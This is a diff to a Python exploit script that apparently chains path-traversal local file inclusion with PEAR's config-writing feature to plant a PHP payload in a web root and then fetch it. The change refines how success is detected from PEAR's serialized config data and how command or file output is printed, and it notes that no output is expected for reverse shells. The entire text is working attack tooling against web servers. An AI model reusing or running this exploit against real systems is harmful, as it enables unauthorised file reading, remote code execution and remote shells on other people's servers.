@@ -288,19 +288,22 @@ def main(argv=None):
         output = result["output"]
         if result["status2"] == 200 and output:
             # Stage 2 fetched the PHP file directly from web root.
+            # Check if this is a valid PEAR config file (proves the file was written).
+            import re
+            is_pear = "#PEAR_Config" in output or "/pear/" in output
+
+            if not is_pear:
+                continue
+
+            # Extract command/file output from PEAR serialized data.
             # PEAR serializes the payload path into config keys like:
             #   s:7:"php_dir";s:NN:"/<output>\n/pear/php";
-            # Extract text between the first '"/' and '/pear'.
-            import re
             m = re.search(r'"/(.+?)\n/pear/', output, re.DOTALL)
             if m:
                 cleaned = m.group(1).strip()
             else:
                 m = re.search(r'"/(.*?)/pear/', output, re.DOTALL)
                 cleaned = m.group(1).strip() if m else ""
-
-            if not cleaned:
-                continue
 
             print("[+] traversal     : %s" % result["include_candidate"])
             print("[+] payload file  : %s (written by PEAR in stage 1)" % result["output_candidate"])
@@ -311,11 +314,14 @@ def main(argv=None):
                 print("[+] file read     : %s" % result.get("read_target", args.read))
                 print("[+] EXPLOIT SUCCESSFUL - File read via LFI")
             print()
-            print("=" * 60)
-            print("OUTPUT:")
-            print("=" * 60)
-            print(cleaned)
-            print("=" * 60)
+            if cleaned:
+                print("=" * 60)
+                print("OUTPUT:")
+                print("=" * 60)
+                print(cleaned)
+                print("=" * 60)
+            else:
+                print("(no visible output — expected for reverse shells and background commands)")
             return 0
 
     print("[-] exploit failed", file=sys.stderr)
